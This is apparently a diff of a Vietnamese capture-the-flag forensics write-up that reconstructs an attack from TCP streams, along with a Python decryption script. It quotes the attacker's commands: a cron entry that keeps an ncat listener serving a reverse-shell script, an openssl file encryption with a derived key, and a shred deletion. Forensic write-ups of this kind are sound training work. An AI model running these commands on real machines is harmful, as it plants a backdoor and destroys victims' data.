@@ -26,7 +26,7 @@ Vì `KEY="$(printf "helloguysitsmehorsehorse" | md5sum | awk '{print $1}')"` (d�
 Tại TCP stream 2, `* * * * * /usr/bin/chmod +x /tmp/revshell.sh && /usr/bin/ncat -k -l 9999 -e /tmp/revshell.sh > /dev/null 2>&1`, attacker thực thi lệnh
 trên để duy trì sự kết nối với máy nạn nhân một cách lén lút, âm thầm.
 
-Một số gói tin dưới có dấu hiệu của RCE (remote control execute), chứa payloads.
+Từ TCP stream thứ 4 trở đi, có dấu hiệu của tấn công RCE (remote control execute), chứa payloads.
 
 <img width="1866" height="596" alt="image" src="https://github.com/user-attachments/assets/3e1f3b86-da4d-443b-96bb-4b3da7232423" />
 
@@ -52,7 +52,7 @@ def decrypt(enc):
     return unpad(cipher.decrypt(enc),16)
 
 
-with open("crypted_payload.txt", "r") as f:
+with open("encrypted_payload.txt", "r") as f:
     data = f.read().strip()
     D = (bytes.fromhex(data)).decode("utf-8", "ignore")
     decrypted = decrypt(D)
@@ -63,8 +63,8 @@ Output:
 KEY=$(printf "%s|%s|%s" "$USER" "$(hostname)" "toiyeuphunu" | md5sum | awk '{print $1}') && openssl aes-128-ecb -K "$KEY" -in flag.txt -out flag.txt.enc
 ```
 
-Vậy KEY dùng để mã hóa `flag.txt` thành `flag.txt.enc` được tính như trên, nên ta cần giá trị `$USER` và `$(hostname)` để giải mã được `flag.txt.enc`.
-Không thể sử dụng `flag.txt` bởi vì đã bị xóa và không thể khôi phục bằng lệnh `shred -vz --remove flag.txt` (sau khi giải mã như trên) tại TCP stream thứ 11.
+Vậy KEY dùng để mã hóa `flag.txt` thành `flag.txt.enc` được tính như trên, nên ta cần giá trị `$USER` và `$(hostname)` trên máy nạn nhân để giải mã được `flag.txt.enc`.
+Không thể truy cập `flag.txt` bởi vì đã bị xóa và không thể khôi phục bằng lệnh `shred -vz --remove flag.txt` (sau khi được giải mã) tại TCP stream thứ 11.
 
 Vậy `$USER` và  `$(hostname)` kiếm ở đâu?
 
